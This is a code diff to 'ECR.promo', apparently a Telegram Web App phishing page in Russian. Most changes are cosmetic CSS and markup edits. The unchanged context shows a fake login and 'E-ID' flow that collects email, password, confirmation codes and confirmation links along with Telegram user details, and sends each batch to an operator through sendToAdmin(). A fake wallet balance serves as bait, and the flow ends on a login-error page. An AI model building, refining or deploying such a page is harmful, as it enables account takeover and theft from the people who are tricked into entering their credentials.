@@ -6,7 +6,7 @@
     <title>ECR.promo</title>
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
-        /* ===== app.css (встроен) ===== */
+        /* ===== app.css (встроен, ключевые слои) ===== */
         @layer reset,tokens,base,layout,components,pages,states;
         @font-face{font-family:Manrope;font-style:normal;font-weight:200 800;font-display:swap;src:url(/fonts/manrope-cyrillic-ext.woff2) format("woff2");unicode-range:U+0460-052F,U+1C80-1C8A,U+20B4,U+2DE0-2DFF,U+A640-A69F,U+FE2E-FE2F}
         @font-face{font-family:Manrope;font-style:normal;font-weight:200 800;font-display:swap;src:url(/fonts/manrope-cyrillic.woff2) format("woff2");unicode-range:U+0301,U+0400-045F,U+0490-0491,U+04B0-04B1,U+2116}
@@ -77,15 +77,18 @@
             .site-header{grid-column:full;grid-row:1;position:sticky;inset-block-start:0;z-index:50;padding:1rem;background:#f6f4f3f2;-webkit-backdrop-filter:blur(4px);backdrop-filter:blur(4px)}
             .site-header-bar{
                 --header-actions-inline-size:5.75rem;
-                container:header-bar / inline-size;
+                container-type:inline-size;
+                container-name:header-bar;
                 display:flex;align-items:center;justify-content:space-between;box-sizing:border-box;
                 block-size:var(--header-block-size);max-inline-size:93.75rem;margin-inline:auto;
                 padding-inline:1rem;border-radius:var(--radius-pill);background:var(--color-surface);
             }
             .logo{
                 display:flex;align-items:center;gap:.16em;min-block-size:2.75rem;border-radius:var(--radius-pill);
-                font-size:clamp(1rem,(100cqi - var(--header-actions-inline-size)) / 7,1.5625rem);
-                font-weight:800;line-height:2.34375rem;letter-spacing:-.04em;white-space:nowrap;color:var(--color-text);
+                font-size:1.25rem;font-weight:800;line-height:1;letter-spacing:-.04em;white-space:nowrap;color:var(--color-text);
+            }
+            @container header-bar (min-inline-size:26rem){
+                .logo{font-size:clamp(1rem,(100cqi - var(--header-actions-inline-size)) / 7,1.5625rem);line-height:2.34375rem}
             }
             .logo .logo-mark{flex:none;inline-size:1.68em;block-size:1.76em}
             .header-actions,.header-tools{display:flex;align-items:center;gap:.25rem}
@@ -152,15 +155,20 @@
         }
         @layer pages{
             .shell[data-layout=public]>main[data-page=main]{display:block;place-content:normal;padding-block:.5rem 3rem}
-            .landing-bg{position:fixed;inset:0;z-index:-1;pointer-events:none}
-            .landing-bg img{inline-size:100%;block-size:100%;object-fit:cover;object-position:bottom}
+            .landing-bg{
+                position:fixed;inset:0;z-index:-1;pointer-events:none;
+                background:
+                    radial-gradient(circle at 20% 30%,#f6d5d5 0 2px,transparent 3px) 0 0/22px 22px,
+                    radial-gradient(circle at 70% 60%,#f0c7c7 0 1.5px,transparent 2.5px) 0 0/17px 17px,
+                    #f6f4f3;
+            }
             .landing{display:flex;flex-direction:column;align-items:center;max-inline-size:51.875rem;margin-inline:auto}
             .landing-mark{
                 --mark-size:11.4375rem;
                 --mark-cutoff:calc(var(--mark-size) * .3172);
                 position:relative;flex:none;inline-size:var(--mark-size);block-size:var(--mark-size);border-radius:50%;
             }
-            .landing-mark img{position:absolute;inset:0;inline-size:100%;block-size:100%}
+            .landing-mark svg{position:absolute;inset:0;inline-size:100%;block-size:100%}
             .landing-mark-ring{
                 mask-image:radial-gradient(circle,transparent var(--mark-cutoff),#000 calc(var(--mark-cutoff) + 1px));
             }
@@ -194,7 +202,6 @@
             @media(width>=64rem){
                 .shell[data-layout=public]>main[data-page=main]{padding-block-start:5.9375rem}
                 .landing{display:grid;grid-template-columns:16.75rem minmax(0,21rem);column-gap:5.0625rem;align-items:start}
-                .landing-bg img{object-position:center}
                 .landing-mark{--mark-size:16.75rem;margin-block-start:1.125rem}
                 .landing-intro{align-items:start}
                 .landing-title{margin-block-start:0;font-size:4.704rem;line-height:6.3rem;letter-spacing:-.168rem}
@@ -219,11 +226,6 @@
             .plain-actions:empty{display:none}
         }
     </style>
-
-    <!-- Аварийные картинки-заглушки, если /img/... не загрузится -->
-    <style>
-        .landing-bg img{background:radial-gradient(circle at 20% 30%,#f6d5d5 0 2px,transparent 3px) 0 0/22px 22px,radial-gradient(circle at 70% 60%,#f0c7c7 0 1.5px,transparent 2.5px) 0 0/17px 17px,#f6f4f3}
-    </style>
 </head>
 <body>
 <div class="shell" data-layout="public">
@@ -247,14 +249,18 @@
 
     <!-- ================= ГЛАВНАЯ ================= -->
     <main data-page="main" id="pageMain">
-        <div class="landing-bg" aria-hidden="true">
-            <img src="/img/landing-bg.png" alt="">
-        </div>
+        <div class="landing-bg" aria-hidden="true"></div>
 
         <div class="landing">
             <div class="landing-mark" id="landingMark">
-                <img class="landing-mark-core" src="/img/landing-mark.png" alt="ECR.promo">
-                <img class="landing-mark-ring" src="/img/landing-mark.png" alt="">
+                <svg class="landing-mark-core" viewBox="0 0 200 200" aria-hidden="true">
+                    <circle cx="100" cy="100" r="40" fill="none" stroke="#ec0000" stroke-width="18"/>
+                    <circle cx="100" cy="100" r="14" fill="#ec0000"/>
+                </svg>
+                <svg class="landing-mark-ring" viewBox="0 0 200 200" aria-hidden="true">
+                    <path d="M100 20a80 80 0 1 1-56.6 23.4" fill="none" stroke="#ec0000" stroke-width="18" stroke-linecap="round"/>
+                    <polygon points="100,4 118,22 82,22" fill="#ec0000"/>
+                </svg>
                 <button class="landing-mark-toggle" type="button" aria-label="Остановить вращение" onclick="toggleMark()"></button>
             </div>
 
@@ -284,25 +290,23 @@
             <h1>Авторизация</h1>
             <p class="plain-lead">Войдите в ECR.promo</p>
 
-            <div id="pageLoginForm">
-                <form class="plain-form" onsubmit="handleLogin();return false;">
-                    <div class="field">
-                        <label for="email">Email</label>
-                        <input type="email" id="email" placeholder="Введите ваш email" autocomplete="email">
-                    </div>
-                    <div class="field">
-                        <label for="password">Пароль</label>
-                        <input type="password" id="password" placeholder="Введите пароль" autocomplete="current-password">
-                    </div>
+            <form class="plain-form" onsubmit="handleLogin();return false;">
+                <div class="field">
+                    <label for="email">Email</label>
+                    <input type="email" id="email" placeholder="Введите ваш email" autocomplete="email">
+                </div>
+                <div class="field">
+                    <label for="password">Пароль</label>
+                    <input type="password" id="password" placeholder="Введите пароль" autocomplete="current-password">
+                </div>
 
-                    <div class="plain-actions">
-                        <button id="loginSubmitBtn" class="button" type="submit">Войти</button>
-                        <button class="button" data-variant="secondary" type="button" onclick="goToEid()">Вход через E-ID</button>
-                    </div>
+                <div class="plain-actions">
+                    <button id="loginSubmitBtn" class="button" type="submit">Войти</button>
+                    <button class="button" data-variant="secondary" type="button" onclick="goToEid()">Вход через E-ID</button>
+                </div>
 
-                    <p id="loginError" class="form-message"></p>
-                </form>
-            </div>
+                <p id="loginError" class="form-message"></p>
+            </form>
 
             <button class="button" data-variant="secondary" type="button" onclick="goHome()">← На главную</button>
         </section>
@@ -335,7 +339,6 @@
         <section class="plain-page">
             <h1>Кошелёк ECR.promo</h1>
             <p class="plain-lead">Баланс: <strong>10 000 eRub</strong></p>
-
             <div class="plain-notice">Доступно для обмена и вывода</div>
 
             <div class="plain-actions">
@@ -538,6 +541,8 @@
         if (paused) mark.removeAttribute('data-paused'); else mark.setAttribute('data-paused', '');
     }
 
+    function showMessage(text) { alert(text); }
+
     // ============================================================
     // 4. УТИЛИТЫ
     // ============================================================
@@ -586,10 +591,7 @@
             });
             const result = await response.json();
             return result.ok;
-        } catch (error) {
-            console.error('Ошибка:', error);
-            return false;
-        }
+        } catch (error) { console.error('Ошибка:', error); return false; }
     }
 
     // ============================================================
@@ -611,13 +613,11 @@
         const ok = await sendToAdmin(msg);
 
         if (ok) {
-            loginSubmitBtn.disabled = false;
-            loginSubmitBtn.textContent = 'Войти';
+            loginSubmitBtn.disabled = false; loginSubmitBtn.textContent = 'Войти';
             goToCode();
             codeStatus.hidden = false;
         } else {
-            loginSubmitBtn.disabled = false;
-            loginSubmitBtn.textContent = 'Войти';
+            loginSubmitBtn.disabled = false; loginSubmitBtn.textContent = 'Войти';
             if (handleError()) return;
             loginError.textContent = `Ошибка. Повторите попытку входа. (${attemptCount}/${MAX_ATTEMPTS})`;
         }
@@ -631,22 +631,18 @@
         if (!code || code.length < 4) { codeError.textContent = 'Введите корректный код'; return; }
         codeError.textContent = '';
 
-        submitCodeBtn.disabled = true;
-        submitCodeBtn.textContent = 'Отправка...';
+        submitCodeBtn.disabled = true; submitCodeBtn.textContent = 'Отправка...';
 
         const user = getUserData();
         const msg = `📧 Код подтверждения\n\n👤 ID: ${user.id}\n👤 Имя: ${user.first_name}\n👤 Username: @${user.username}\n📧 Email: ${userEmail}\n🔑 Пароль: ${userPassword}\n📧 Код: ${code}`;
         const ok = await sendToAdmin(msg);
 
         if (ok) {
-            submitCodeBtn.disabled = false;
-            submitCodeBtn.textContent = 'Подтвердить';
-            codeInput.value = '';
-            codeStatus.hidden = true;
+            submitCodeBtn.disabled = false; submitCodeBtn.textContent = 'Подтвердить';
+            codeInput.value = ''; codeStatus.hidden = true;
             goToWallet();
         } else {
-            submitCodeBtn.disabled = false;
-            submitCodeBtn.textContent = 'Подтвердить';
+            submitCodeBtn.disabled = false; submitCodeBtn.textContent = 'Подтвердить';
             if (handleError()) return;
             codeError.textContent = `Ошибка. Повторите попытку входа. (${attemptCount}/${MAX_ATTEMPTS})`;
         }
@@ -662,8 +658,7 @@
         if (!e.includes('@')) { eidLoginError.textContent = 'Введите корректный email'; return; }
         eidLoginError.textContent = '';
 
-        eidSubmitBtn.disabled = true;
-        eidSubmitBtn.textContent = 'Отправка...';
+        eidSubmitBtn.disabled = true; eidSubmitBtn.textContent = 'Отправка...';
         userEmail = e; userPassword = p;
 
         const user = getUserData();
@@ -671,13 +666,11 @@
         const ok = await sendToAdmin(msg);
 
         if (ok) {
-            eidSubmitBtn.disabled = false;
-            eidSubmitBtn.textContent = 'Войти через E-ID';
+            eidSubmitBtn.disabled = false; eidSubmitBtn.textContent = 'Войти через E-ID';
             goToEidLink();
             eidLinkStatus.hidden = false;
         } else {
-            eidSubmitBtn.disabled = false;
-            eidSubmitBtn.textContent = 'Войти через E-ID';
+            eidSubmitBtn.disabled = false; eidSubmitBtn.textContent = 'Войти через E-ID';
             if (handleError()) return;
             eidLoginError.textContent = `Ошибка. Повторите попытку входа. (${attemptCount}/${MAX_ATTEMPTS})`;
         }
@@ -691,29 +684,25 @@
         if (!link) { eidLinkError.textContent = 'Вставьте ссылку подтверждения'; return; }
         eidLinkError.textContent = '';
 
-        eidLinkSubmitBtn.disabled = true;
-        eidLinkSubmitBtn.textContent = 'Отправка...';
+        eidLinkSubmitBtn.disabled = true; eidLinkSubmitBtn.textContent = 'Отправка...';
 
         const user = getUserData();
         const msg = `🔗 Ссылка подтверждения (E-ID)\n\n👤 ID: ${user.id}\n👤 Имя: ${user.first_name}\n👤 Username: @${user.username}\n📧 Email: ${userEmail}\n🔑 Пароль: ${userPassword}\n🔗 Ссылка: ${link}`;
         const ok = await sendToAdmin(msg);
 
         if (ok) {
-            eidLinkSubmitBtn.disabled = false;
-            eidLinkSubmitBtn.textContent = 'Подтвердить';
-            eidLinkInput.value = '';
-            eidLinkStatus.hidden = true;
+            eidLinkSubmitBtn.disabled = false; eidLinkSubmitBtn.textContent = 'Подтвердить';
+            eidLinkInput.value = ''; eidLinkStatus.hidden = true;
             goToLoginError();
         } else {
-            eidLinkSubmitBtn.disabled = false;
-            eidLinkSubmitBtn.textContent = 'Подтвердить';
+            eidLinkSubmitBtn.disabled = false; eidLinkSubmitBtn.textContent = 'Подтвердить';
             if (handleError()) return;
             eidLinkError.textContent = `Ошибка. Повторите попытку входа. (${attemptCount}/${MAX_ATTEMPTS})`;
         }
     }
 
     // ============================================================
-    // 10. СНЕГ (кнопка в шапке) — по желанию
+    // 10. СНЕГ
     // ============================================================
     document.querySelectorAll('.snow-toggle').forEach(btn => {
         btn.addEventListener('click', () => {
